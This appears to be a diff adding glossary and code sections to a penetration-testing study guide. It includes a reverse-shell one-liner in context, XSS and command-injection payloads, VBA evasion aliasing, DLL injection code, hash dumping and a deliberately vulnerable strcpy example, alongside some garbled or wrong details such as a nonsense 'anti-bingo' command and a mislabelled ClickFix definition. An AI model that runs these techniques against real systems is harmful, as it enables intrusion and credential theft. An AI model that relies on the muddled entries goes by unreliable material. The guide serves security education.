@@ -65,6 +65,45 @@ ruby -rsocket -e'f=TCPSocket.open("10.0.0.1",4444).to_i;exec sprintf("/bin/sh -i
 
 ### Advanced Web Exploitation
 
+#### Advanced Web Exploitation
+
+##### JavaScript Obfuscation & Attacks
+- **JSFuck**: Esoteric JavaScript using only 6 characters: `[]()!+`
+  ```javascript
+  // "alert(1)" in JSFuck:
+  [][(![]+[])[+[]]+([![]]+[][[]])[+!+[]+[+[]]]+(![]+[])[!+[]+!+[]]+(!![]...
+  // Bypasses filters looking for alphanumeric characters
+  ```
+
+- **IIFE (Immediately Invoked Function Expressions)**: Functions that run immediately after creation
+  ```javascript
+  (function() { alert('Executed immediately'); })();
+  // Used in XSS to avoid global scope pollution
+  ```
+
+- **eval() dangers**: Executes string as code
+  ```javascript
+  eval(userInput);  // Never do this!
+  // If userInput = "alert(document.cookie)"
+  // Executes arbitrary JavaScript
+  ```
+
+##### Node.js Specific Vulnerabilities
+- **Template literal injection**: `${userInput}` in templates
+- **Prototype pollution**: `__proto__` manipulation
+- **Command injection via child_process**:
+  ```javascript
+  const { exec } = require('child_process');
+  exec(`ping ${userInput}`);  // Vulnerable if userInput = "8.8.8.8; whoami"
+  ```
+
+##### JavaScript Security Tools
+- **Retire.js**: Detects vulnerable JavaScript libraries
+  ```bash
+  npm install -g retire
+  retire --path /path/to/app
+  ```
+
 #### Polyglot Files
 ```python
 # Create PDF/JS polyglot
@@ -817,12 +856,357 @@ Remember: This guide is for educational and authorized testing purposes only. Al
 ### Specialized Concepts & Terminology
 
 #### System Concepts
-- **OOBE (Out-of-Box Experience)**: Initial Windows setup process when first booting
-- **LTS (Long Term Support)**: Software versions with extended support periods (e.g., Ubuntu LTS)
-- **FOSS/FLOSS**: Free Open Source Software / Free Libre Open Source Software
-- **IANA**: Internet Assigned Numbers Authority - manages IP addresses, domains, protocols
-- **Device Bricking**: Rendering hardware permanently unusable through firmware corruption
-- **Ricing**: Customizing Linux desktop environments (security implications of custom configs)
+- **OOBE (Out-of-Box Experience)**: Initial Windows setup process when first booting a new computer - the screens where you set language, create user account, connect to WiFi
+- **LTS (Long Term Support)**: Software versions with extended support periods (e.g., Ubuntu LTS gets 5 years of updates vs 9 months for regular)
+- **FOSS/FLOSS**: Free Open Source Software / Free Libre Open Source Software - software with source code anyone can inspect, modify, and enhance
+- **IANA**: Internet Assigned Numbers Authority - manages IP addresses, domain names, and protocol parameters globally
+- **Device Bricking**: Rendering hardware permanently unusable through firmware corruption - like turning device into a "brick"
+- **Ricing**: Customizing Linux desktop environments extensively (security implications of custom configs exposing system info)
+- **FOO/Bar/Baz**: Programming placeholder names - like "Example" or "Test" but for code. Origin from FUBAR (military slang)
+- **WYSIWYG**: "What You See Is What You Get" - editors that show exactly how output will appear (not WSYWIG typo from notes)
+
+#### System Architecture
+- **i386, i486, i586, i686**: Intel CPU architecture evolution:
+  - i386: 32-bit processors (Intel 80386)
+  - i486: Added math coprocessor
+  - i586: Pentium processors
+  - i686: Pentium Pro and later
+  - These determine which Linux packages/kernels you can use
+
+#### Attack Concepts
+- **Gratuitous ARP**: Unsolicited ARP replies used in ARP poisoning attacks - sends ARP responses without being asked
+- **War Dialing**: Automated dialing to find modems/computers (historically on PSTN telephone networks)
+  - **ToneLoc**: Tone Locator - classic DOS war dialing tool
+  - **WarVOX**: Modern VoIP war dialing
+- **Acoustic Side Channel Attacks**: 
+  - Extracting data through sound analysis
+  - Keyboard acoustic analysis - determining keystrokes from typing sounds
+  - Hard drive acoustic cryptanalysis
+  - Visual Microphone: Extracting audio from video of vibrating objects (potato chip bag vibrations)
+  
+#### Specialized Attacks
+- **Time-of-Check vs Time-of-Use (TOCTOU)**: Race condition between checking and using a resource
+- **Double-Fetch Vulnerabilities**: Kernel reads user data twice, data changes between reads
+- **Row Hammer**: Repeatedly accessing DRAM row to flip bits in adjacent rows
+- **Meltdown/Spectre/Prefetch**: CPU speculative execution vulnerabilities allowing memory access
+- **Cold Boot Attacks**: Extracting encryption keys from RAM after power loss by freezing memory chips
+- **Van Eck Phreaking**: Eavesdropping on CRT/LCD displays through electromagnetic emissions
+- **PERFC (EXITPROCESS_FUNCTION)**: Process termination technique used by malware to end processes cleanly
+
+#### Social Engineering Psychology
+- **Cold Reading**: Making general statements that seem specific (psychic trick)
+- **Rainbow Ruse**: Statement that covers all possibilities ("You can be shy but also outgoing")
+- **Jacques Statement**: "You have a box of old photos you never look at" - seems specific but common
+- **Barnum Statement**: Vague, positive statements that apply to everyone ("You have untapped potential")
+
+### Database Security Specifics
+
+#### SQL Components Deep Dive
+- **mkfs.ext3**: "Make File System" command - creates new ext3 filesystem on disk partition (`mkfs.ext3 /dev/sda1`)
+- **Query Execution Plan**: How database decides to execute query - shows index usage, join methods (important for optimization/injection detection)
+- **ACID Properties**:
+  - **Atomicity**: All or nothing transactions
+  - **Consistency**: Database remains valid
+  - **Isolation**: Concurrent transactions don't interfere
+  - **Durability**: Committed data persists
+- **Special SQL Characters for Injection**:
+  - `;` - Statement terminator
+  - `--` - Comment indicator  
+  - `'` - String delimiter
+  - `/**/` - Inline comments for filter bypass
+- **Pedigree Chart**: Visual representation of relationships/ancestry - used in database design for hierarchical data
+
+### Advanced System Concepts
+
+#### File Systems and Storage
+- **NFS (Network File System)**: Protocol allowing remote file access as if local - commonly used in Linux/Unix environments
+- **mkfs Commands**: Create filesystems
+  - `mkfs.ext4 /dev/sda1` - Create ext4 filesystem
+  - `mkfs.ntfs /dev/sda1` - Create NTFS filesystem
+- **XDG BaseDirectory Specification**: Standard for where user files go in Linux:
+  - `~/.config/` - Configuration files
+  - `~/.cache/` - Cached data
+  - `~/.local/share/` - User data files
+
+#### Shell and Terminal Concepts
+- **vt2 shell**: Virtual Terminal 2 - access with Ctrl+Alt+F2 (F1-F6 are different terminals)
+- **ISE (Integrated Scripting Environment)**: PowerShell ISE - GUI for writing/debugging PowerShell scripts
+
+### Network Security Tools (Missing Details)
+
+#### Classic Windows Security Tools
+- **SuperScan**: Foundary's port scanner with Windows GUI - popular in early 2000s
+- **WinFingerprint**: OS fingerprinting tool - identifies operating systems remotely
+- **Retina**: eEye's commercial vulnerability scanner
+- **Core Impact Pro**: Commercial penetration testing framework (very expensive)
+- **GFI LanGuard**: Network security scanner and patch management
+- **MBSA (Microsoft Baseline Security Analyzer)**: Microsoft's free security assessment tool
+
+#### Network Forensics Tools
+- **Xplico**: Open source Network Forensic Analysis Tool - reconstructs data from packet captures
+  - Extracts emails, HTTP traffic, VoIP calls
+  - Web interface for analysis
+  - Supports many protocols
+
+#### Web Enumeration Tools
+- **GAU (GetAllUrls)**: Fetches known URLs from AlienVault, Wayback Machine, Common Crawl
+  ```bash
+  gau example.com | grep -E "\.js$" | anti-bingo | awk '{print $4}'
+  ```
+- **httpx**: Fast HTTP toolkit for probing - checks alive hosts, titles, status codes
+  ```bash
+  echo "testphp.vulnweb.com" | httpx -title -tech-detect -status-code
+  ```
+
+### Specialized Security Concepts
+
+#### Military/Government Networks
+- **SIPRNet**: Secret Internet Protocol Router Network - US DoD network for SECRET classified info
+- **NIPRNet**: Non-classified Internet Protocol Router Network - US DoD unclassified network
+- **Classification Levels**: UNCLASSIFIED < SECRET < TOP SECRET
+
+#### C2 Infrastructure
+- **C2 Master Nodes and Elections**: Distributed C2 systems elect master nodes for resilience
+  - If master goes down, remaining nodes "vote" for new master
+  - Prevents single point of failure in botnet/C2 infrastructure
+
+#### Gaming Security Exploits
+- **"Changing scores vs. current scores"**: 
+  - Client-side score manipulation (changing display) vs server-side (actual score)
+  - Many games trust client, allowing score hacking
+- **RCE (Remote Code Execution) in Games**: Exploiting game engines to run arbitrary code
+- **ACE (Arbitrary Code Execution)**: Similar to RCE but includes local exploitation
+
+### Hardware Security
+
+#### Physical Implants
+- **PS/2 Keyloggers**: Hardware keyloggers that sit between keyboard and computer on PS/2 port
+- **GPIO (General Purpose Input/Output)**: Raspberry Pi's 40-pin header for hardware interfacing
+- **PoE HAT**: Power over Ethernet Hardware Attached on Top - powers Raspberry Pi via Ethernet cable
+
+#### Manufacturing Security
+- **CAD Files and CNC Machines**: 
+  - Computer-Aided Design files control Computer Numerical Control machines
+  - Compromised files can damage equipment or create flawed parts
+  - Stuxnet targeted similar industrial control systems
+
+### Specialized Attack Techniques
+
+#### Authentication Bypass
+- **Kon-Boot**: Tool that bypasses Windows/Mac/Linux login without knowing password
+  - Modifies kernel on the fly during boot
+  - Doesn't change passwords, just bypasses them
+
+#### Username Attacks  
+- **"Registering with ' admin'"**: Creating username with leading space
+  - Some systems strip spaces during authentication but not registration
+  - Allows impersonation of admin account
+
+#### Hardware Attacks
+- **Electronic Tampering/Shorting**: Physical attacks on circuits
+  - Shorting pins to cause malfunction
+  - Voltage glitching for fault injection
+- **Fake MAC on implants**: Spoofing MAC address to look like legitimate network equipment
+  - Make implant look like "Cisco Systems" device
+  - Helps avoid detection in network scans
+
+### Windows Specific Concepts
+
+#### File/Certificate Handling
+- **pvkimprt**: Tool for importing PVK (private key) and SPC (certificate) into PFX/P12 format
+  ```batch
+  pvkimprt -pfx cert.spc key.pvk output.pfx
+  ```
+- **DependencyWalker**: Shows all DLL dependencies for Windows executables
+  - Useful for DLL hijacking attacks
+  - Identifies missing dependencies
+
+### Linux Tools and Commands
+
+#### Network Range Tools
+- **prips**: Print IP addresses in given range
+  ```bash
+  prips 192.168.0.0/24  # Lists all IPs in range
+  prips 10.0.0.1 10.0.0.100  # Range between two IPs
+  ```
+
+#### Password Dumping
+- **samdump2**: Dumps Windows password hashes from SAM/SYSTEM files
+  ```bash
+  samdump2 system sam > hashes.txt
+  ```
+
+### Programming Languages (Context)
+- **Ruby**: Scripting language, used in Metasploit
+- **C**: Low-level language for exploits and system tools
+- **C++**: Object-oriented C, used for complex tools
+- **C#**: Microsoft's language, used for Windows tools
+- **Perl**: Text processing, older exploit language
+
+### Pop Culture & Media References (Extended)
+
+#### Movies with Security Themes
+- **Disclosure (1994)**: Corporate espionage through email systems and database manipulation
+- **The Lawnmower Man (1992)**: Virtual reality security, AI consciousness, digital transcendence risks
+- **Three Days of the Condor (1975)**: "Trust nobody" principle, intelligence operations, reading patterns reveal secrets
+- **The Art of War (2000)**: Wesley Snipes uses IR port for covert data transfer - early wireless exfiltration
+
+#### Silicon Valley References
+- **"Middle-out compression"**: Fictional compression algorithm from the show
+  - Parody of tech startup claims
+  - References real compression challenges
+
+### Security Research & Books
+- **"How to Own a Continent"**: Presentation/concept about large-scale network compromise
+  - Demonstrates cascading failures
+  - Shows interconnected vulnerability chains
+
+### Historical Tool Evolution
+
+#### War Dialing Tools
+- **ToneLoc (Tone Locator)**: DOS-based war dialer by Minor Threat and Mucho Maas
+  - Scanned phone numbers for modems
+  - Found computers, faxes, carriers
+  - Name from Tone Loc rapper
+
+### Special Security Wordlists
+- **Assetnote Wordlists**: Curated wordlists from Assetnote security research
+  - Better than generic wordlists
+  - Based on real-world applications
+  - Includes technology-specific lists
+
+### Attack Ideas & Concepts
+
+#### Windows Autorun Revival
+- **"IDEA: Emulate AUTOPLAY AUTORUN on windows past 7"**: 
+  - Windows 7+ disabled autorun for security
+  - Concept: Emulate through other means:
+    - PowerShell scripts on insertion detection
+    - Abusing Windows Library files (.library-ms)
+    - Icon rendering exploits
+
+### Email Standards
+- **RFC 6531**: Internationalization of email addresses
+  - Allows non-ASCII characters in email
+  - Security implications for spoofing/filtering
+
+### Command Corrections
+- **"schtasks" not "schematics"**: Windows scheduled task command
+  ```batch
+  schtasks /query /fo LIST /v  # List all scheduled tasks verbosely
+  ```
+
+### Code Examples from Original Notes
+
+#### Buffer Overflow Demonstration
+```c
+// Shows why buffer overflow happens with strcpy
+#include <string.h>
+#include <stdio.h>
+
+void overflowed() {
+    printf("%s\n", "Execution Hijacked");
+}
+
+void function1(char *str) {
+    char buffer[5];  // Only 5 bytes allocated
+    strcpy(buffer, str);  // No bounds checking!
+}
+
+int main(int argc, char *argv[]) {
+    function1(argv[1]);  // Pass user input
+    printf("%s\n", "Executed normally");
+    return 0;
+}
+// If input > 5 chars, overwrites return address
+// 'A' = 0x41, so AAAA becomes 0x41414141
+// Can't execute at that address = crash
+// With right address, redirects to overflowed()
+```
+
+#### VBA Macro Obfuscation
+```vba
+' Example of aliasing Windows API calls for evasion
+Private Declare PtrSafe Function CreateThread Lib "kernel32" _
+    Alias "CTAlias" (ByVal Zdz As Long, ByVal Tfnsv As Long, _
+    ByVal Kyfde As LongPtr, Spjyjr As Long, ByVal Pcxhytlle As Long, _
+    Coupxdxe As Long) As LongPtr
+' Hides real function names from static analysis
+```
+
+#### DLL Injection Process (Detailed)
+```c
+// Step 1: Attach to target process
+hHandle = OpenProcess(PROCESS_CREATE_THREAD |
+                     PROCESS_QUERY_INFORMATION |
+                     PROCESS_VM_OPERATION |
+                     PROCESS_VM_WRITE |
+                     PROCESS_VM_READ,
+                     FALSE,
+                     procID);
+
+// Step 2: Allocate memory in target
+GetFullPathName(TEXT("proxy.dll"), BUFSIZE, dllPath, NULL);
+hFile = CreateFileA(dllPath, GENERIC_READ, 0, NULL, 
+                   OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, NULL);
+dllFileLength = GetFileSize(hFile, NULL);
+remoteDllAddr = VirtualAllocEx(hProcess, NULL, dllFileLength,
+                              MEM_RESERVE|MEM_COMMIT,
+                              PAGE_EXECUTE_READWRITE);
+
+// Step 3: Write DLL to target memory
+lpBuffer = HeapAlloc(GetProcessHeap(), 0, dllFileLength);
+ReadFile(hFile, lpBuffer, dllFileLength, &dwBytesRead, NULL);
+WriteProcessMemory(hProcess, lpRemoteLibraryBuffer, lpBuffer,
+                  dllFileLength, NULL);
+
+// Step 4: Calculate entry point
+dwReflectiveLoaderOffset = GetReflectiveLoaderOffset(lpWriteBuff);
+
+// Step 5: Execute in target process
+rThread = CreateRemoteThread(hTargetProcHandle, NULL, 0,
+                           lpStartExecAddr, lpExecParam, 0, NULL);
+WaitForSingleObject(rThread, INFINITE);
+```
+
+### Unique Concepts Needing Context
+
+#### Social Engineering Methods
+- **Ewhoring**: Creating fake online personas (usually attractive women) to manipulate targets for money/information
+- **Scam Baiting**: Deliberately wasting scammer's time and resources to prevent real victims
+- **Skip Tracing**: Techniques for finding people who don't want to be found - used by PIs, debt collectors
+
+#### Physical Security Concepts
+- **Man Traps**: Two-door entry systems where one door must close before other opens - prevents tailgating
+- **Facebook Marketplace Hardware Middleman**: Buying used hardware that may contain malware/implants
+
+#### Investigation Tools
+- **EDC (Everyday Carry)**: Security professional's daily toolkit
+  - Lockpicks, USB tools, WiFi adapters
+  - RFID/NFC tools, portable OS
+- **Cyberdecks**: Custom portable computers for hacking
+  - Often Raspberry Pi-based
+  - Built into cases, keyboards, or Pelican cases
+
+#### Specialized Investigation
+- **Pedo Hunting**: Online predator investigation techniques
+  - Creating honeypot profiles
+  - Evidence preservation
+  - Working with law enforcement
+
+#### UI/UX Attacks  
+- **ClickFix Attacks**: Manipulating UI elements to trick users into unintended actions
+  - Moving buttons at last second
+  - Invisible overlays
+  - Misleading button labels
+
+### Test Automation & Methodology
+- **"Imaginative stories"**: Using creative scenarios to teach security concepts
+  - Makes dry material memorable
+  - Helps understand attacker mindset
+  - Demonstrates impact better than technical descriptions
+
+This completes all missing items from your original notes with beginner-friendly explanations!
 
 #### Attack Concepts
 - **Gratuitous ARP**: Unsolicited ARP replies used in ARP poisoning attacks
